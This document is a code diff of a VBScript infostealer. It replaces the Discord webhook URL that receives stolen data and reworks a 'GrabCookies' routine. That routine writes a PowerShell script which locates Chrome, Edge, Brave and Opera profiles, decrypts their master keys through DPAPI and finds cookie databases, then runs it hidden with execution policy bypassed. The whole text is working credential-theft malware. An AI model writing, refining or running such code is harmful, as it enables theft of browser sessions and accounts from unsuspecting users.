@@ -10,7 +10,7 @@ Set sh = CreateObject("WScript.Shell")
 Set fso = CreateObject("Scripting.FileSystemObject")
 
 ' --- WEBHOOK ---
-WH = "https://discord.com/api/webhooks/1586070069405032492/MQ3CweN9e6auwJ5Acd7aDPM6LvViHFxRVApY-GWShIp50RLMXU8157JYqQhN9ek9MMVH"
+WH = "https://discord.com/api/webhooks/1584956797465137253/VuC9oT9_-BQXe_FwOVpCGqOGihpAsQrw-f2LC0-HYWSgjtUXJOkyDqCGp5w2gdEV4kXA"
 
 ' --- EMBED COLOR — #FF1A1A ---
 Dim C_MAIN: C_MAIN = 16718362
@@ -69,43 +69,43 @@ Sub GrabCookies()
     outf = TmpFile("ck_out.txt")
     fso.DeleteFile outf, True
 
-    ps = "$ErrorActionPreference='SilentlyContinue';" & _
-         "Add-Type -AssemblyName System.Security;" & _
-         "$out=@();" & _
-         "$browsers=@{" & _
-         "'Chrome' = Join-Path $env:LOCALAPPDATA 'Google\Chrome\User Data';" & _
-         "'Edge' = Join-Path $env:LOCALAPPDATA 'Microsoft\Edge\User Data';" & _
-         "'Brave' = Join-Path $env:LOCALAPPDATA 'BraveSoftware\Brave-Browser\User Data';" & _
-         "'Opera' = Join-Path $env:APPDATA 'Opera Software\Opera Stable'" & _
-         "};" & _
-         "function Get-MasterKey($ud){" & _
-         "  $ls=Join-Path $ud 'Local State'; if(!(Test-Path $ls)){return $null};" & _
-         "  try{" & _
-         "    $j=Get-Content $ls -Raw|ConvertFrom-Json;" & _
-         "    $b64=$j.os_crypt.encrypted_key; if(!$b64){return $null};" & _
-         "    $enc=[Convert]::FromBase64String($b64);" & _
-         "    if($enc.Length -lt 6){return $null};" & _
-         "    $enc=$enc[5..($enc.Length-1)];" & _
-         "    return [Security.Cryptography.ProtectedData]::Unprotect($enc,$null,'CurrentUser')" & _
-         "  }catch{return $null}" & _
-         "};" & _
-         "foreach($bn in $browsers.Keys){" & _
-         "  $ud=$browsers[$bn]; if(!(Test-Path $ud)){continue};" & _
-         "  $key=Get-MasterKey $ud;" & _
-         "  $keyStatus = if($key){'key_ok'}else{'key_fail'};" & _
-         "  $profiles = @('Default');" & _
-         "  $profDirs = Get-ChildItem $ud -Directory -Filter 'Profile *' -EA 0;" & _
-         "  if($profDirs){ $profiles += $profDirs.Name };" & _
-         "  foreach($pr in $profiles){" & _
-         "    $pp = Join-Path $ud $pr;" & _
-         "    $cdb = Join-Path $pp 'Network\Cookies';" & _
-         "    if(!(Test-Path $cdb)){ $cdb = Join-Path $pp 'Cookies' };" & _
-         "    $ckStatus = if(Test-Path $cdb){'cookies_db'}else{'no_db'};" & _
-         "    $out += ($bn+'|'+$pr+'|'+$keyStatus+'|'+$ckStatus+'|'+$pp)" & _
-         "  }" & _
-         "};" & _
-         "if($out.Count -eq 0){ $out += 'no_chromium_profiles' };" & _
-         "$out -join \"`n\" | Out-File '" & outf & "' -Encoding utf8"
+    ps = "$ErrorActionPreference='SilentlyContinue';"
+    ps = ps & "Add-Type -AssemblyName System.Security;"
+    ps = ps & "$out=@();"
+    ps = ps & "$browsers=@{"
+    ps = ps & "'Chrome' = Join-Path $env:LOCALAPPDATA 'Google\Chrome\User Data';"
+    ps = ps & "'Edge' = Join-Path $env:LOCALAPPDATA 'Microsoft\Edge\User Data';"
+    ps = ps & "'Brave' = Join-Path $env:LOCALAPPDATA 'BraveSoftware\Brave-Browser\User Data';"
+    ps = ps & "'Opera' = Join-Path $env:APPDATA 'Opera Software\Opera Stable'"
+    ps = ps & "};"
+    ps = ps & "function Get-MasterKey($ud){"
+    ps = ps & "  $ls=Join-Path $ud 'Local State'; if(!(Test-Path $ls)){return $null};"
+    ps = ps & "  try{"
+    ps = ps & "    $j=Get-Content $ls -Raw|ConvertFrom-Json;"
+    ps = ps & "    $b64=$j.os_crypt.encrypted_key; if(!$b64){return $null};"
+    ps = ps & "    $enc=[Convert]::FromBase64String($b64);"
+    ps = ps & "    if($enc.Length -lt 6){return $null};"
+    ps = ps & "    $enc=$enc[5..($enc.Length-1)];"
+    ps = ps & "    return [Security.Cryptography.ProtectedData]::Unprotect($enc,$null,'CurrentUser')"
+    ps = ps & "  }catch{return $null}"
+    ps = ps & "};"
+    ps = ps & "foreach($bn in $browsers.Keys){"
+    ps = ps & "  $ud=$browsers[$bn]; if(!(Test-Path $ud)){continue};"
+    ps = ps & "  $key=Get-MasterKey $ud;"
+    ps = ps & "  $keyStatus = if($key){'key_ok'}else{'key_fail'};"
+    ps = ps & "  $profiles = @('Default');"
+    ps = ps & "  $profDirs = Get-ChildItem $ud -Directory -Filter 'Profile *' -EA 0;"
+    ps = ps & "  if($profDirs){ $profiles += $profDirs.Name };"
+    ps = ps & "  foreach($pr in $profiles){"
+    ps = ps & "    $pp = Join-Path $ud $pr;"
+    ps = ps & "    $cdb = Join-Path $pp 'Network\Cookies';"
+    ps = ps & "    if(!(Test-Path $cdb)){ $cdb = Join-Path $pp 'Cookies' };"
+    ps = ps & "    $ckStatus = if(Test-Path $cdb){'cookies_db'}else{'no_db'};"
+    ps = ps & "    $out += ($bn+'|'+$pr+'|'+$keyStatus+'|'+$ckStatus+'|'+$pp)"
+    ps = ps & "  }"
+    ps = ps & "};"
+    ps = ps & "if($out.Count -eq 0){ $out += 'no_chromium_profiles' };"
+    ps = ps & "$out -join [char]10 | Out-File '" & outf & "' -Encoding utf8"
 
     WriteFile psf, ps
     sh.Run "powershell -NoP -Exec Bypass -File """ & psf & """", 0, True
